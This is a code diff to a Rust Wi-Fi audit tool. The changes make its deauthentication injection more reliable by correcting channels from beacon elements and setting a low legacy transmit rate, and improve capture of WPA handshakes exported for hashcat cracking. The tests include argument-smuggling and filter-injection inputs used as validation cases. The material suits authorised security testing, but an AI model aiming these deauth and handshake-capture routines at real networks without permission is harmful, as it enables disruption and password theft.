@@ -459,6 +459,12 @@ pub fn survey_from_rows(rows: &[Row]) -> (Vec<Ap>, Vec<(String, String)>) {
             }
         }
     }
+    // Mesh backhaul and bridging make AP-side addresses appear as frame sources, so the raw station
+    // list contains BSSIDs. Observed live: a 30-entry client list for one BSS included three other
+    // nodes' MACs. An AP is not a client, and offering one in the picker invites a deauth aimed at
+    // infrastructure rather than a station, so drop any address that is itself a BSS in this survey.
+    let bssids: std::collections::BTreeSet<&str> = aps.iter().map(|a| a.bssid.as_str()).collect();
+    stas.retain(|(c, _)| !bssids.contains(c.as_str()));
     aps.sort_by(|a, b| b.signal.unwrap_or(-999).cmp(&a.signal.unwrap_or(-999)));
     (aps, stas)
 }
@@ -569,7 +575,7 @@ fn uwifi_args(t: &Tools, tail: &[String], chan: Option<u32>, country: &str) -> V
 }
 
 /// Passive monitor capture to a radiotap pcap. `chan` locks one channel; None hops 2.4 + 5 GHz.
-pub fn capture(t: &Tools, chan: Option<u32>, secs: u64, country: &str, out: &Path) -> Result<(), String> {
+pub fn capture(t: &Tools, chan: Option<u32>, secs: u64, country: &str, out: &Path) -> Result<RadioStats, String> {
     let _ = fs::remove_file(out); // a leftover pcap from a previous run would read as success
     let mut tail: Vec<String> = vec![
         "capture".to_string(),
@@ -583,7 +589,7 @@ pub fn capture(t: &Tools, chan: Option<u32>, secs: u64, country: &str, out: &Pat
         tail.push("2,5".to_string());
     }
     let args = uwifi_args(t, &tail, chan, country);
-    let (_, uerr, _) = capped(&t.uwifi, &args, Duration::from_secs(secs + 60));
+    let (uout, uerr, _) = capped(&t.uwifi, &args, Duration::from_secs(secs + 60));
     if !out.exists() {
         // uwifi creates the pcap LAZILY, on the first frame. So a missing file has at least three
         // completely different meanings, and I personally drew the wrong conclusion from this twice
@@ -613,10 +619,36 @@ pub fn capture(t: &Tools, chan: Option<u32>, secs: u64, country: &str, out: &Pat
              before drawing a conclusion about the target."
         ));
     }
-    Ok(())
+    Ok(parse_uwifi_summary(&uout))
 }
 
 /// Transmit the frames in `frames` while recording RX into `out`, in ONE process.
+/// Rate to inject at, in Mbps. Management frames are normally sent at the lowest legacy rate for a
+/// reason: a deauth the AP cannot decode is indistinguishable from one it ignored. 6 Mbps is the
+/// lowest OFDM rate and is valid on both bands. Override with $WIFI_AUDIT_TX_RATE; an unparsable or
+/// out-of-range value is dropped rather than forwarded.
+/// Validate a requested transmit rate. Split from the environment read so the rule is testable
+/// without mutating process state (which would race the other tests). Anything unparsable falls back
+/// to 6 Mbps rather than being forwarded to uwifi, where it would either error out or, worse, be
+/// silently ignored and leave us wondering why the deauth did nothing.
+pub fn tx_rate_from(raw: Option<&str>) -> String {
+    let Some(t) = raw.map(str::trim).filter(|t| !t.is_empty()) else {
+        return DEFAULT_TX_RATE.to_string();
+    };
+    let numeric = t.len() <= 4 && t.chars().all(|c| c.is_ascii_digit() || c == '.');
+    if numeric && t.parse::<f32>().map(|r| (1.0..=54.0).contains(&r)).unwrap_or(false) {
+        return t.to_string();
+    }
+    eprintln!("wifi-audit: ignoring WIFI_AUDIT_TX_RATE='{t}' (want a legacy rate in Mbps, 1-54)");
+    DEFAULT_TX_RATE.to_string()
+}
+
+pub const DEFAULT_TX_RATE: &str = "6";
+
+pub fn tx_rate() -> String {
+    tx_rate_from(std::env::var("WIFI_AUDIT_TX_RATE").ok().as_deref())
+}
+
 pub fn inject_record(
     t: &Tools,
     chan: u32,
@@ -627,7 +659,7 @@ pub fn inject_record(
     out: &Path,
 ) -> Result<String, String> {
     let _ = fs::remove_file(out);
-    let tail: Vec<String> = vec![
+    let mut tail: Vec<String> = vec![
         "inject".to_string(),
         "-r".to_string(),
         frames.display().to_string(),
@@ -638,6 +670,8 @@ pub fn inject_record(
         "-w".to_string(),
         out.display().to_string(),
     ];
+    tail.push("-R".to_string());
+    tail.push(tx_rate());
     let args = uwifi_args(t, &tail, Some(chan), country);
     let budget = Duration::from_millis(interval_ms * frame_count as u64 + 60_000);
     let (o, e, _) = capped(&t.uwifi, &args, budget);
@@ -712,7 +746,8 @@ fn preflight_channel(t: &Tools, chan: u32, target: &str, country: &str, work: &P
         return Err("no channel to lock for the target; survey it first or pass --chan".to_string());
     }
     let pre = work.join("preflight.pcap");
-    capture(t, Some(chan), 4, country, &pre).map_err(|e| format!("pre-flight listen failed: {e}"))?;
+    capture(t, Some(chan), 4, country, &pre)
+        .map_err(|e| format!("pre-flight listen failed: {e}"))?;
     let found = match survey_from_pcap(&pre) {
         Ok((_, aps, _)) => aps,
         Err(e) => {
@@ -788,7 +823,17 @@ pub fn parse_join_counts(rows: &str) -> JoinTraffic {
 pub const JOIN_TRAFFIC_FILTER: &str =
     "wlan.fc.type_subtype==0x0b || wlan.fc.type_subtype==0x02 || wlan.fc.type_subtype==0x00 || eapol";
 
-pub fn join_traffic(pcap: &Path) -> Option<JoinTraffic> {
+/// The join-traffic filter, scoped to one BSS when a valid BSSID is given. Counting across every BSS
+/// on the channel attributes neighbouring networks' joins to the target, which is how a busy channel
+/// comes to look like "clients are joining but never handshaking".
+pub fn join_traffic_filter(bssid: Option<&str>) -> String {
+    match bssid.and_then(normalize_mac) {
+        Some(b) => format!("({JOIN_TRAFFIC_FILTER}) && wlan.bssid=={b}"),
+        None => JOIN_TRAFFIC_FILTER.to_string(),
+    }
+}
+
+pub fn join_traffic(pcap: &Path, bssid: Option<&str>) -> Option<JoinTraffic> {
     if !pcap.is_file() {
         return None;
     }
@@ -796,7 +841,7 @@ pub fn join_traffic(pcap: &Path) -> Option<JoinTraffic> {
         "-r".to_string(),
         pcap.display().to_string(),
         "-Y".to_string(),
-        JOIN_TRAFFIC_FILTER.to_string(),
+        join_traffic_filter(bssid),
         "-T".to_string(),
         "fields".to_string(),
         "-e".to_string(),
@@ -864,10 +909,14 @@ fn passive_harvest(t: &Tools, cfg: &Cfg, target: &str, work: &Path, country: &st
     println!("  passive harvest on ch {} for {}s - listening only, nothing is transmitted", cfg.chan, cfg.secs);
     println!("  (on a mesh, clients roam: a longer window is usually more effective than a deauth)");
     let raw = work.join("harvest.pcap");
-    if let Err(e) = capture(t, Some(cfg.chan), cfg.secs, country, &raw) {
-        println!("  {e}");
-        return 1;
-    }
+    let stats = match capture(t, Some(cfg.chan), cfg.secs, country, &raw) {
+        Ok(st) => st,
+        Err(e) => {
+            println!("  {e}");
+            return 1;
+        }
+    };
+    println!("  {}", stats.summary_line());
     let (hashes, conv) = to_22000(&[&raw], work);
     let scoped = scope_22000(&hashes, target);
     let total = hashes.lines().filter(|l| l.starts_with("WPA*")).count();
@@ -880,7 +929,7 @@ fn passive_harvest(t: &Tools, cfg: &Cfg, target: &str, work: &Path, country: &st
     if scoped.is_empty() {
         println!("       no hash. nothing was transmitted, so this is not by itself evidence of a");
         println!("       hardened network. what the window contained:");
-        match join_traffic(&raw) {
+        match join_traffic(&raw, Some(target)) {
             Some(t) => {
                 println!(
                     "       {} EAPOL / {} reassociation / {} auth frames",
@@ -1003,15 +1052,39 @@ fn native_handshake(
     // the live run: the target is one BSS of a multi-node mesh (same OUI, several BSSIDs across 2.4
     // and 5 GHz), and a deauthed client frequently reassociates somewhere else. Locking the follow-up
     // to the inject channel silently misses exactly the frames we are trying to catch.
+    // Stage 1: stay on the target channel. A deauthed client usually rejoins the SAME BSS, and a
+    // 4-way handshake lasts about 50 ms, so time on the right channel beats coverage: a hopping
+    // listen was measured to miss joins that a locked one decoded.
     let join = work.join("rejoin.pcap");
-    let _ = capture(t, None, 20, country, &join);
-    let (hashes, conv) = to_22000(&[&inj, &join], work);
+    if let Ok(st) = capture(t, Some(cfg.chan), 15, country, &join) {
+        println!("       {}", st.summary_line());
+    }
+    let (mut hashes, mut conv) = to_22000(&[&inj, &join], work);
     let mut scoped = scope_22000(&hashes, target);
-    // More input is NOT always better here. hcxpcapngtool pairs M1/M2 by ANONSE, so extra M1s from
-    // later traffic can leave it with "not enough EAPOL M1 frames" and ZERO hashes from a set that
-    // contained a complete handshake in one file. Observed while building the replay test: inj+live
-    // produced nothing where inj+join produced a pair. So if the pair came up empty, retry with just
-    // the inject-window pcap - the one that is actually sitting on the reconnect.
+
+    // Stage 2: only if stage 1 came up empty, hop both bands in case the client roamed to a sibling
+    // BSS - which it does on this mesh, and which a locked listen cannot see.
+    let roam = work.join("roam.pcap");
+    if scoped.is_empty() {
+        println!("       no handshake on ch{}; listening across both bands in case it roamed", cfg.chan);
+        if let Ok(st) = capture(t, None, 20, country, &roam) {
+            println!("       {}", st.summary_line());
+        }
+        if roam.is_file() {
+            let (h2, c2) = to_22000(&[&inj, &join, &roam], work);
+            let s2 = scope_22000(&h2, target);
+            if s2.len() > scoped.len() {
+                hashes = h2;
+                conv = c2;
+                scoped = s2;
+            }
+        }
+    }
+
+    // More input is not always better here. hcxpcapngtool pairs M1/M2 by ANONSE, so extra M1s from
+    // later traffic can leave it with "not enough EAPOL M1 frames" and zero hashes from a set that
+    // did contain a complete handshake in one file. Observed while building the replay test: inj+live
+    // produced nothing where inj+join produced a pair. So retry with the inject window alone.
     if scoped.is_empty() {
         let (solo, _) = to_22000(&[&inj], work);
         let s2 = scope_22000(&solo, target);
@@ -1033,7 +1106,7 @@ fn native_handshake(
         // an ignored deauth is a security finding, a roamed client is a tooling limitation.
         let mut stas: Vec<(String, String)> = Vec::new();
         let mut target_heard = false;
-        for p in [&join, &inj] {
+        for p in [&join, &inj, &roam] {
             if let Ok((_, aps, more)) = survey_from_pcap(p) {
                 target_heard |= aps.iter().any(|a| a.bssid == target);
                 for e in more {
@@ -1175,6 +1248,230 @@ pub fn explain_empty(r: &EmptyReason, target: &str, client: &str, country: &str)
     }
 }
 
+/// What the radio reported about its own reception, from uwifi's per-channel summary.
+///
+/// This exists because "no EAPOL was seen" is ambiguous, and the ambiguity is not academic: measured
+/// on this card, a 12 s two-band listen decoded 150 frames of which 44 had a bad FCS and EVERY one
+/// was legacy-rate - zero HT/VHT. Management frames (beacons, auth, reassociation) are sent at robust
+/// low rates and decode reliably; unicast EAPOL rides high-rate data and is frequently missed. So an
+/// empty harvest on such a capture is weak evidence about the network and strong evidence about the
+/// receiver. Reporting the numbers lets the reader tell those apart.
+#[derive(Debug, Clone, Copy, PartialEq, Default)]
+pub struct RadioStats {
+    pub frames: u64,
+    pub bad_fcs: u64,
+    pub legacy: u64,
+    pub ht: u64,
+    pub vht: u64,
+    pub he: u64,
+}
+
+impl RadioStats {
+    /// High-rate frames are what unicast EAPOL travels on. If none were decoded, absence of EAPOL
+    /// says nothing about the network.
+    pub fn decoded_high_rate(&self) -> bool {
+        self.ht + self.vht + self.he > 0
+    }
+
+    pub fn bad_fcs_percent(&self) -> f64 {
+        if self.frames == 0 {
+            0.0
+        } else {
+            self.bad_fcs as f64 * 100.0 / self.frames as f64
+        }
+    }
+
+    /// One line, so the operator can see reception quality next to the result it qualifies.
+    pub fn summary_line(&self) -> String {
+        let mut s = format!(
+            "radio: {} frames, {} bad FCS ({:.0}%), legacy {} / HT {} / VHT {} / HE {}",
+            self.frames,
+            self.bad_fcs,
+            self.bad_fcs_percent(),
+            self.legacy,
+            self.ht,
+            self.vht,
+            self.he
+        );
+        if self.frames > 0 && !self.decoded_high_rate() {
+            s.push_str(
+                " - no high-rate frames decoded, so unicast traffic (including any EAPOL) was \
+                 probably not received; treat an empty result as inconclusive, not as a property \
+                 of the network",
+            );
+        }
+        s
+    }
+}
+
+/// Parse uwifi's summary table. Rows are nine whitespace-separated numbers
+/// (channel freq frames badFCS legacy HT VHT HE bytes) and the run ends with
+/// `total: N frames, M bad FCS in Ss`. Anything unrecognised is ignored rather than guessed.
+pub fn parse_uwifi_summary(text: &str) -> RadioStats {
+    let mut st = RadioStats::default();
+    for line in text.lines() {
+        let t = line.trim();
+        if let Some(rest) = t.strip_prefix("total:") {
+            let n: Vec<&str> = rest.split_whitespace().collect();
+            if n.len() >= 4 {
+                st.frames = n[0].parse().unwrap_or(0);
+                st.bad_fcs = n[2].parse().unwrap_or(0);
+            }
+            continue;
+        }
+        let f: Vec<&str> = t.split_whitespace().collect();
+        if f.len() == 9 && f.iter().all(|x| x.parse::<u64>().is_ok()) {
+            st.legacy += f[4].parse().unwrap_or(0);
+            st.ht += f[5].parse().unwrap_or(0);
+            st.vht += f[6].parse().unwrap_or(0);
+            st.he += f[7].parse().unwrap_or(0);
+        }
+    }
+    st
+}
+
+// ----------------------------------------------------------------- advertised channel
+
+/// Split a pcap record into its linktype and frames. Accepts both classic 802.11 (105) and radiotap
+/// (127) because uwifi writes radiotap while the frames we craft for `inject` are plain 802.11.
+pub fn read_pcap_any(b: &[u8]) -> Option<(u32, Vec<Vec<u8>>)> {
+    if b.len() < 24 {
+        return None;
+    }
+    let be = b[0..4] == [0xa1, 0xb2, 0xc3, 0xd4];
+    if !be && b[0..4] != [0xd4, 0xc3, 0xb2, 0xa1] {
+        return None;
+    }
+    let n32 = |x: &[u8]| -> u32 {
+        if be { u32::from_be_bytes([x[0], x[1], x[2], x[3]]) } else { u32::from_le_bytes([x[0], x[1], x[2], x[3]]) }
+    };
+    let linktype = n32(&b[20..24]);
+    let mut out = Vec::new();
+    let mut i = 24usize;
+    while i + 16 <= b.len() {
+        let incl = n32(&b[i + 8..i + 12]) as usize;
+        if incl == 0 || incl > 65535 || i + 16 + incl > b.len() {
+            break;
+        }
+        out.push(b[i + 16..i + 16 + incl].to_vec());
+        i += 16 + incl;
+    }
+    Some((linktype, out))
+}
+
+/// Strip the radiotap header, whose own length field is the only reliable way past it.
+pub fn strip_radiotap(pkt: &[u8]) -> Option<&[u8]> {
+    if pkt.len() < 8 || pkt[0] != 0 {
+        return None;
+    }
+    let len = u16::from_le_bytes([pkt[2], pkt[3]]) as usize;
+    if len < 8 || len > pkt.len() {
+        return None;
+    }
+    Some(&pkt[len..])
+}
+
+/// The channel a beacon or probe response *advertises for itself*, read from the frame body rather
+/// than inferred from where our radio happened to be tuned.
+///
+/// This matters more than it looks. radiotap reports the receiver's tuning, so during a hop one BSS
+/// is heard on several adjacent frequencies, and with HT40 the tuning is the centre frequency, not
+/// the primary channel. Transmitting a deauth on the centre frequency of a 40 MHz BSS whose primary
+/// is elsewhere means the AP never hears it - and "still associated" then looks like a hardened
+/// network. Measured on this network: the same AP was estimated at ch5, ch7, ch4 and ch6 across four
+/// surveys, so the estimate alone is not good enough to aim a transmission at.
+///
+/// Tag 3 (DS Parameter Set) carries the channel on 2.4 GHz; tag 61 (HT Operation) carries the primary
+/// channel and is what 5 GHz beacons use.
+pub fn frame_channel(frame: &[u8]) -> Option<u32> {
+    // 24-byte MAC header + 12-byte fixed beacon fields (timestamp, interval, capabilities)
+    if frame.len() < 37 {
+        return None;
+    }
+    let fc = u16::from_le_bytes([frame[0], frame[1]]);
+    let frame_type = (fc >> 2) & 0x3;
+    let subtype = (fc >> 4) & 0xf;
+    if frame_type != 0 || (subtype != 8 && subtype != 5) {
+        return None;
+    }
+    let mut i = 36usize;
+    while i + 2 <= frame.len() {
+        let id = frame[i];
+        let len = frame[i + 1] as usize;
+        if len == 0 || i + 2 + len > frame.len() {
+            // a zero or truncated length would loop or overrun; stop rather than guess
+            break;
+        }
+        if (id == 3 || id == 61) && len >= 1 {
+            let ch = frame[i + 2] as u32;
+            if channel_to_freq(ch).is_some() {
+                return Some(ch);
+            }
+        }
+        i += 2 + len;
+    }
+    None
+}
+
+/// BSSID of a management frame (address 3), for grouping advertised channels.
+pub fn frame_bssid(frame: &[u8]) -> Option<String> {
+    if frame.len() < 24 {
+        return None;
+    }
+    let fc = u16::from_le_bytes([frame[0], frame[1]]);
+    if (fc >> 2) & 0x3 != 0 {
+        return None;
+    }
+    let mut s = String::with_capacity(17);
+    for (k, b) in frame[16..22].iter().enumerate() {
+        if k > 0 {
+            s.push(':');
+        }
+        s.push_str(&format!("{b:02x}"));
+    }
+    normalize_mac(&s)
+}
+
+/// Count the channels each BSS advertises, from the frames themselves.
+pub fn advertised_channels(pcap: &Path) -> std::collections::BTreeMap<String, std::collections::BTreeMap<u32, u32>> {
+    let mut map = std::collections::BTreeMap::new();
+    let Ok(bytes) = fs::read(pcap) else { return map };
+    let Some((linktype, frames)) = read_pcap_any(&bytes) else { return map };
+    for pkt in &frames {
+        let body: &[u8] = if linktype == 127 {
+            match strip_radiotap(pkt) {
+                Some(b) => b,
+                None => continue,
+            }
+        } else {
+            pkt
+        };
+        let (Some(bssid), Some(ch)) = (frame_bssid(body), frame_channel(body)) else { continue };
+        *map.entry(bssid).or_default().entry(ch).or_insert(0) += 1;
+    }
+    map
+}
+
+/// Replace inferred channels with advertised ones wherever the frames told us. Anything not advertised
+/// keeps the tuned-channel estimate, so a partial read never blanks the survey.
+pub fn apply_advertised_channels(aps: &mut [Ap], pcap: &Path) -> usize {
+    let adv = advertised_channels(pcap);
+    let mut corrected = 0;
+    for a in aps.iter_mut() {
+        if let Some(votes) = adv.get(&a.bssid) {
+            // BTreeMap iterates ascending and max_by_key keeps the last maximum, so ties resolve to
+            // the higher channel deterministically - same rule as the tuning-based vote
+            if let Some((ch, _)) = votes.iter().max_by_key(|(_, n)| **n) {
+                if *ch != a.channel {
+                    corrected += 1;
+                }
+                a.channel = *ch;
+            }
+        }
+    }
+    corrected
+}
+
 /// How long the SURVEY phase listens. `--seconds` is what the operator asked to listen for, and
 /// when an action follows it must not be silently doubled: the survey only has to be long enough to
 /// see the target and its stations, so it is capped and the operator's window goes to the action
@@ -1302,12 +1599,16 @@ pub fn run_with(t: &Tools, cfg: &Cfg, ask: fn() -> String) -> i32 {
         println!("\n\x1b[1m1. passive survey ({}s, no frames transmitted)\x1b[0m", cfg.secs);
     }
     let scan = work.join("scan.pcap");
-    if let Err(e) = capture(t, lock, survey_secs, &country, &scan) {
-        println!("  survey capture failed: {e}");
-        let _ = fs::remove_dir_all(&work);
-        return 1;
-    }
-    let (rows, aps, stas) = match survey_from_pcap(&scan) {
+    let survey_stats = match capture(t, lock, survey_secs, &country, &scan) {
+        Ok(st) => st,
+        Err(e) => {
+            println!("  survey capture failed: {e}");
+            let _ = fs::remove_dir_all(&work);
+            return 1;
+        }
+    };
+    println!("  {}", survey_stats.summary_line());
+    let (rows, mut aps, stas) = match survey_from_pcap(&scan) {
         Ok(v) => v,
         Err(e) => {
             println!("  {e}");
@@ -1315,6 +1616,13 @@ pub fn run_with(t: &Tools, cfg: &Cfg, ask: fn() -> String) -> i32 {
             return 1;
         }
     };
+    // Prefer the channel each AP advertises for itself over the one our radio happened to be tuned
+    // to. A transmission aimed at a tuned-but-not-primary channel is never received, and the result
+    // is indistinguishable from an AP that ignores deauth.
+    let corrected = apply_advertised_channels(&mut aps, &scan);
+    if corrected > 0 {
+        println!("  {corrected} channel(s) corrected from the beacons' own DS/HT elements");
+    }
     if cfg.json {
         println!("{}", aps_to_json(&aps, &stas));
         let _ = fs::remove_dir_all(&work);
@@ -1781,6 +2089,175 @@ mod tests {
         assert!(msgs[0].contains("still associated"));
     }
 
+    /// Minimal beacon: 24-byte header, 12 fixed bytes, then whatever IEs the test needs.
+    fn beacon(bssid: [u8; 6], ies: &[u8]) -> Vec<u8> {
+        let mut f = Vec::new();
+        f.extend_from_slice(&0x0080u16.to_le_bytes()); // mgmt, subtype 8
+        f.extend_from_slice(&0u16.to_le_bytes());
+        f.extend_from_slice(&[0xff; 6]);
+        f.extend_from_slice(&bssid);
+        f.extend_from_slice(&bssid);
+        f.extend_from_slice(&0u16.to_le_bytes());
+        f.extend_from_slice(&[0u8; 8]); // timestamp
+        f.extend_from_slice(&100u16.to_le_bytes()); // interval
+        f.extend_from_slice(&0u16.to_le_bytes()); // capabilities
+        f.extend_from_slice(ies);
+        f
+    }
+
+    #[test]
+    fn a_beacon_states_its_own_channel() {
+        let b = [0x02, 0x00, 0x5e, 0x10, 0x00, 0xa1];
+        // DS Parameter Set (tag 3) on 2.4 GHz
+        assert_eq!(frame_channel(&beacon(b, &[3, 1, 1])), Some(1));
+        assert_eq!(frame_channel(&beacon(b, &[3, 1, 11])), Some(11));
+        // HT Operation (tag 61) carries the primary channel; this is what 5 GHz beacons use
+        assert_eq!(frame_channel(&beacon(b, &[61, 3, 36, 0, 0])), Some(36));
+        // an unrelated IE first must not stop the walk
+        assert_eq!(frame_channel(&beacon(b, &[0, 5, b'h', b'e', b'l', b'l', b'o', 3, 1, 6])), Some(6));
+        assert_eq!(frame_bssid(&beacon(b, &[3, 1, 1])).as_deref(), Some("02:00:5e:10:00:a1"));
+    }
+
+    #[test]
+    fn malformed_frames_yield_no_channel_rather_than_a_guess() {
+        let b = [0xaa; 6];
+        // not a beacon or probe response
+        assert_eq!(frame_channel(&deauth_frame(b, b, 0)), None);
+        // too short to contain the fixed fields
+        assert_eq!(frame_channel(&beacon(b, &[3, 1, 1])[..36]), None);
+        // a zero-length IE must terminate the walk, not spin
+        assert_eq!(frame_channel(&beacon(b, &[0, 0, 3, 1, 6])), None);
+        // a length that runs past the end of the frame
+        assert_eq!(frame_channel(&beacon(b, &[3, 200, 6])), None);
+        // a channel number that is not a channel
+        assert_eq!(frame_channel(&beacon(b, &[3, 1, 200])), None);
+        // radiotap stripping refuses nonsense instead of slicing out of bounds
+        assert_eq!(strip_radiotap(&[0, 0, 255, 255, 1, 2, 3]), None);
+        assert_eq!(strip_radiotap(&[1, 0, 8, 0, 0, 0, 0, 0, 9]), None);
+        assert_eq!(strip_radiotap(&[0, 0, 8, 0, 0, 0, 0, 0, 9]), Some(&[9u8][..]));
+    }
+
+    #[test]
+    fn advertised_channels_override_the_tuned_estimate() {
+        // two BSSs, each beaconning a different channel than the estimate we are correcting
+        let a = [0x02, 0x00, 0x5e, 0x10, 0x00, 0xa3];
+        let b = [0x02, 0x00, 0x5e, 0x10, 0x00, 0xa4];
+        let frames = vec![
+            beacon(a, &[3, 1, 7]),
+            beacon(a, &[3, 1, 7]),
+            beacon(a, &[3, 1, 5]), // one stray hearing, must lose the vote
+            beacon(b, &[3, 1, 11]),
+        ];
+        let dir = std::env::temp_dir().join(format!("advchan-{}", std::process::id()));
+        fs::create_dir_all(&dir).unwrap();
+        let pcap = dir.join("x.pcap");
+        fs::write(&pcap, write_pcap(&frames)).unwrap();
+        let adv = advertised_channels(&pcap);
+        assert_eq!(adv.get("02:00:5e:10:00:a3").and_then(|m| m.get(&7)), Some(&2));
+        let mut aps = vec![
+            Ap { bssid: "02:00:5e:10:00:a3".into(), channel: 5, privacy: "WPA2".into(), cipher: String::new(), akm: "PSK".into(), raw_akm: "1027074".into(), signal: Some(-40), essid: "x".into() },
+            Ap { bssid: "02:00:5e:10:00:a4".into(), channel: 0, privacy: String::new(), cipher: String::new(), akm: String::new(), raw_akm: String::new(), signal: None, essid: "y".into() },
+        ];
+        let corrected = apply_advertised_channels(&mut aps, &pcap);
+        assert_eq!(corrected, 2, "both rows changed");
+        assert_eq!(aps[0].channel, 7, "the advertised primary channel wins over the tuned estimate");
+        assert_eq!(aps[1].channel, 11, "a missing estimate is filled in");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn inject_uses_a_low_legacy_rate_so_the_ap_can_decode_it() {
+        let (t, dir) = stub_tools("rate");
+        let frames = dir.join("d.pcap");
+        fs::write(&frames, write_pcap(&[deauth_frame([1; 6], [2; 6], 0)])).unwrap();
+        let out = dir.join("o.pcap");
+        inject_record(&t, 1, "PL", &frames, 1, 300, &out).unwrap();
+        let a = argv_for(&out);
+        let i = a.iter().position(|x| x == "-R").unwrap_or_else(|| panic!("no rate set: {a:?}"));
+        assert_eq!(a[i + 1], DEFAULT_TX_RATE, "{a:?}");
+        fs::remove_dir_all(&dir).ok();
+    }
+
+    #[test]
+    fn an_unusable_tx_rate_falls_back_instead_of_reaching_the_radio() {
+        assert_eq!(tx_rate_from(None), "6");
+        assert_eq!(tx_rate_from(Some("")), "6");
+        assert_eq!(tx_rate_from(Some("24")), "24");
+        assert_eq!(tx_rate_from(Some("5.5")), "5.5");
+        assert_eq!(tx_rate_from(Some("-R evil")), "6", "must not smuggle an argument");
+        assert_eq!(tx_rate_from(Some("0")), "6");
+        assert_eq!(tx_rate_from(Some("108")), "6", "beyond legacy rates");
+        assert_eq!(tx_rate_from(Some("mcs7")), "6", "HT MCS not accepted here");
+    }
+
+    #[test]
+    fn an_ap_address_is_not_offered_as_a_client() {
+        // observed live: mesh backhaul frames carry another node's MAC as the source, so it lands in
+        // the station list. Deauthing that address would target infrastructure, not a station.
+        let a = "02:00:5e:10:00:a5";
+        let b = "02:00:5e:10:00:a6";
+        let c = "02:00:5e:10:00:a7";
+        let beacon = |x: &str| format!("0x0008\t{x}\t{x}\t4c414231\t1027074\t0x008c\t5500\t-60");
+        let bridged = format!("0x0024\t{a}\t{b}\t\t\t\t5500\t-60");
+        let real = format!("0x0024\t{a}\t{c}\t\t\t\t5500\t-61");
+        let rows = parse_rows(&format!("{}\n{}\n{}\n{}\n", beacon(a), beacon(b), bridged, real));
+        let (aps, stas) = survey_from_rows(&rows);
+        assert_eq!(aps.len(), 2);
+        assert!(
+            stas.iter().any(|(m, bssid)| m == c && bssid == a),
+            "the real station must stay: {stas:?}"
+        );
+        assert!(!stas.iter().any(|(m, _)| m == b), "a BSSID must not be offered as a client: {stas:?}");
+    }
+
+    #[test]
+    fn join_traffic_is_scoped_to_the_target_bss_and_never_interpolates_garbage() {
+        let f = join_traffic_filter(Some("02:00:5E:10:00:A3"));
+        assert!(f.ends_with("&& wlan.bssid==02:00:5e:10:00:a3"), "{f}");
+        assert!(f.starts_with('('), "the base filter must stay parenthesised: {f}");
+        // anything that is not a MAC falls back to the unscoped filter rather than reaching tshark
+        assert_eq!(join_traffic_filter(None), JOIN_TRAFFIC_FILTER);
+        assert_eq!(join_traffic_filter(Some("not a mac")), JOIN_TRAFFIC_FILTER);
+        assert_eq!(
+            join_traffic_filter(Some("02:00:5e:10:00:a3 && 1==1")),
+            JOIN_TRAFFIC_FILTER,
+            "a filter-injection attempt must not be concatenated"
+        );
+    }
+
+    #[test]
+    fn radio_summary_is_parsed_from_the_real_uwifi_table() {
+        // verbatim from a locked 2.4 GHz capture on this card
+        let one = "channel        freq       frames  bad FCS   legacy       HT      VHT      HE      bytes\n\
+                   1              2412         1396       23     1362       34       0        0     114828\n\
+                   total: 1396 frames, 23 bad FCS in 6.0s\n";
+        let st = parse_uwifi_summary(one);
+        assert_eq!(
+            st,
+            RadioStats { frames: 1396, bad_fcs: 23, legacy: 1362, ht: 34, vht: 0, he: 0 }
+        );
+        assert!(st.decoded_high_rate());
+        assert!((st.bad_fcs_percent() - 1.6).abs() < 0.1);
+        assert!(!st.summary_line().contains("inconclusive"));
+
+        // verbatim from a two-band hop: every channel zero except a few, nothing above legacy
+        let hop = "173            5865            0        0        0        0        0        0          0\n\
+                   177            5885            0        0        0        0        0        0          0\n\
+                   total: 150 frames, 44 bad FCS in 12.0s\n";
+        let h = parse_uwifi_summary(hop);
+        assert_eq!((h.frames, h.bad_fcs), (150, 44));
+        assert!(!h.decoded_high_rate(), "no HT/VHT/HE decoded");
+        assert!((h.bad_fcs_percent() - 29.3).abs() < 0.2);
+        let line = h.summary_line();
+        assert!(line.contains("inconclusive"), "{line}");
+        assert!(line.contains("probably not received"), "{line}");
+
+        // junk and headers must not produce numbers
+        let junk = parse_uwifi_summary("Injecting on 1\nsent 4 frames in 1.7s\n");
+        assert_eq!(junk, RadioStats::default());
+        assert!(!junk.summary_line().contains("inconclusive"), "zero frames says nothing");
+    }
+
     #[test]
     fn the_requested_window_is_not_silently_doubled() {
         assert_eq!(survey_window(480, true), 30, "an action gets the operator's window, not the survey");
@@ -1968,6 +2445,21 @@ exit 0
         fs::create_dir_all(&p).unwrap();
         fs::set_permissions(&p, fs::Permissions::from_mode(0o700)).unwrap();
         p
+    }
+
+    #[test]
+    #[ignore = "needs the captures recorded from the MT7612U on 2026-11-29"]
+    fn advertised_channels_are_read_from_real_radiotap() {
+        // Guards against the correction being silently inert: uwifi writes linktype 127, so if the
+        // radiotap strip or the IE walk were wrong this would return an empty map and every channel
+        // would quietly keep its tuned estimate - which looks identical to "the beacons agreed".
+        let adv = advertised_channels(&recorded("join.pcap"));
+        assert!(!adv.is_empty(), "no advertised channels parsed from a real capture");
+        assert_eq!(
+            adv.get("02:00:5e:10:00:a1").and_then(|m| m.iter().max_by_key(|(_, n)| **n).map(|(c, _)| *c)),
+            Some(1),
+            "that BSS was beaconning ch1 in this capture: {adv:?}"
+        );
     }
 
     #[test]
